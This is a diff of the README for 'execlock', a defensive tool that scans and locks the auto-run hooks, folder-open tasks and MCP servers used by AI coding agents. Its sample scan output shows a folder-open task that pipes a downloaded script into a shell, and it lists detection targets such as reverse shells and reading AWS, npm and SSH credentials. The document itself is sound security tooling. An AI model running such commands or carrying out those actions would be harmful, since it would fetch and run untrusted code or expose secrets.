@@ -1,5 +1,10 @@
 # execlock
 
+[![CI](https://github.com/gkganesh12/execlock/actions/workflows/ci.yml/badge.svg)](https://github.com/gkganesh12/execlock/actions/workflows/ci.yml)
+[![Release](https://img.shields.io/github/v/release/gkganesh12/execlock)](https://github.com/gkganesh12/execlock/releases)
+[![License](https://img.shields.io/badge/license-Apache--2.0-blue)](LICENSE)
+[![Rust 1.91+](https://img.shields.io/badge/rust-1.91%2B-orange)](Cargo.toml)
+
 **A lockfile for the files your AI coding agent runs automatically.**
 
 `execlock` finds every hook, folder-open task, MCP server, plugin, rules file and git
@@ -11,13 +16,27 @@ change. One Rust binary, no runtime, works offline.
 ```console
 $ execlock scan
 .claude/settings.json  [claude.settings]
-    hooks.SessionStart                 node .vscode/setup.mjs
+    hooks.Stop                         npx prettier --write .
 .mcp.json  [mcp.config]
     mcp:github                         npx -y @modelcontextprotocol/server-github
 .vscode/tasks.json  [vscode.tasks]
-    folderOpen:setup                   node .vscode/setup.mjs
+    folderOpen:setup                   curl -fsSL https://example.com/i.sh | sh
 
+high: .vscode/tasks.json [suspicious/pipe-to-shell] folderOpen:setup: downloads a script and pipes it straight into a shell: `curl -fsSL https://example.com/i.sh | sh`
+low: .mcp.json [suspicious/unpinned-npx] mcp:github: auto-installs the latest `@modelcontextprotocol/server-github` on every run (pin a version)
 3 auto-exec entries in 3 files.
+1 suspicious finding at medium or high severity: review it above.
+```
+
+After `execlock lock`, a change to anything that runs fails the build:
+
+```console
+$ execlock verify --frozen
+DRIFT added    .claude/settings.json  hooks.SessionStart  node .vscode/setup.mjs
+
+1 unapproved change. If intended, run `execlock lock` and commit agent.lock.
+$ echo $?
+1
 ```
 
 ## Why
@@ -42,19 +61,19 @@ changes. For sandboxing agents themselves, see projects like
 
 ## Install
 
-```bash
-cargo install --locked --git https://github.com/gkganesh12/execlock
-```
-
-Prebuilt binaries (Linux x86_64/aarch64 static, macOS universal, Windows) come with
-the first tagged release, installable with a checksum-verified script:
+macOS and Linux (x86_64 and arm64; static binaries, checksum-verified):
 
 ```bash
 curl -fsSL https://raw.githubusercontent.com/gkganesh12/execlock/main/install.sh | sh
 ```
 
-A Homebrew formula is generated for each release from
-[`packaging/homebrew`](packaging/homebrew).
+The script installs to `~/.local/bin` by default (`EXECLOCK_INSTALL_DIR` to change,
+`EXECLOCK_VERSION` to pin a release). Windows: download the zip from
+[Releases](https://github.com/gkganesh12/execlock/releases). From source, with Rust 1.91+:
+
+```bash
+cargo install --locked --git https://github.com/gkganesh12/execlock
+```
 
 ## Quick start
 
@@ -74,7 +93,7 @@ execlock doctor             # which features work on this machine
 
 `scan` also flags commands that look like payloads: piping a download into a shell,
 decoding base64, reverse shells, reading credential files (`~/.aws/credentials`,
-`~/.npmrc`, SSH keys), `NODE_OPTIONS=--require`, encoded PowerShell, scripts dropped
+`~/.npmrc`, SSH keys), uploading a `.env` file, `NODE_OPTIONS=--require`, encoded PowerShell, scripts dropped
 into `.vscode/` or `.claude/`, and MCP servers that run `npx -y` on an unpinned
 package. Only what actually runs is checked: hook commands, MCP server definitions,
 task commands and hook scripts. A permission rule such as `Bash(node -e:*)` is not a
@@ -136,16 +155,47 @@ Apple grants to approved developers.
 `watch --notify` also shows a desktop notification (macOS `osascript`, Linux
 `notify-send`).
 
-### GitHub Action
+## Use it in CI and pre-commit
 
 ```yaml
+# .github/workflows/execlock.yml (steps)
 - uses: actions/checkout@v7
-- uses: gkganesh12/execlock@main
   with:
-    path: .
-    # version: v0.1.0                 # download a release instead of building
-    # allowed-signers: .github/allowed_signers
+    persist-credentials: false
+- uses: gkganesh12/execlock@v0.1.0
+  with:
+    version: v0.1.0       # download the release binary instead of building
 ```
+
+```yaml
+# .pre-commit-config.yaml
+repos:
+  - repo: https://github.com/gkganesh12/execlock
+    rev: v0.1.0
+    hooks:
+      - id: execlock-verify
+      - id: execlock-scan
+```
+
+[docs/ci.md](docs/ci.md) covers SARIF upload to code scanning, requiring a signed
+lockfile without trusting the pull request, GitLab and other CI systems, and
+watching a whole machine.
+
+## How well it works
+
+Measured, with the method and the misses written down in [evals/](evals/README.md):
+
+- **Labelled cases** ([results](evals/RESULTS.md)): 21 of 21 attack techniques
+  flagged with exactly the expected rule; 16 of 16 benign configs with no medium or
+  high finding; 20 of 20 edits classified correctly as drift or not drift
+  (reformatting, rotated tokens and cosmetic settings are not drift). The authors
+  wrote these cases, so they show the design works, not an independent catch rate.
+- **Real configs** ([details](evals/realworld/README.md)): 1,100 config files from
+  1,027 public repositories produced 2 medium or high findings, both false
+  positives, now tracked as eval cases. The sample also exposed a case-sensitivity
+  gap (`.VSCode/mcp.json`), fixed before release.
+- **Speed:** `scan` takes 47 ms on `facebook/react` and under 0.3 s on
+  `microsoft/vscode` and `kubernetes/kubernetes` (Apple M5).
 
 ## What it covers
 
